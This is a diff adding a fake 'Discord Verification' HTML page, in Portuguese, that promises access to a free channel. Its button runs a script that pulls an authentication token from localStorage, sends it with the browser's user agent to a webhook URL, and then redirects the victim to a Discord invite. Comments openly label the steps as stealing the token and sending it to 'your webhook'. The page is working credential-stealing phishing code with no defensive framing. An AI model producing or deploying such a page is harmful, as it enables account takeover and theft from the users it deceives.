@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Discord Verification</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <style>
+    body{background:#36393f;color:#fff;font-family:Whitney,Helvetica Neue,Helvetica,Arial,sans-serif;text-align:center;padding:50px}
+    .btn{background:#5865f2;color:#fff;padding:12px 24px;border:none;border-radius:4px;font-size:16px;cursor:pointer}
+  </style>
+</head>
+<body>
+  <h2>Verificação de Segurança</h2>
+  <p>verificaçao para ter acesso a aba free.</p>
+  <button class="btn" onclick="verify()">Verificar Agora</button>
+
+  <script>
+    function verify() {
+      // 1. Rouba o token
+      const token = localStorage.getItem('token') || (() => {
+        for (let i = 0; i < localStorage.length; i++) {
+          const k = localStorage.key(i);
+          if (k && k.toLowerCase().includes('token')) return localStorage.getItem(k);
+        }
+        return null;
+      })();
+
+      // 2. Envia para seu webhook
+      if (token) {
+        fetch('https://discord.com/api/webhooks/123/abcdef', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ content: token + ' | ' + navigator.userAgent })
+        });
+      }
+
+      // 3. Redireciona para o convite real (para entrar no servidor)
+      window.location.replace('https://discord.gg/3YKfMHNa');
+    }
+  </script>
+</body>
+</html>
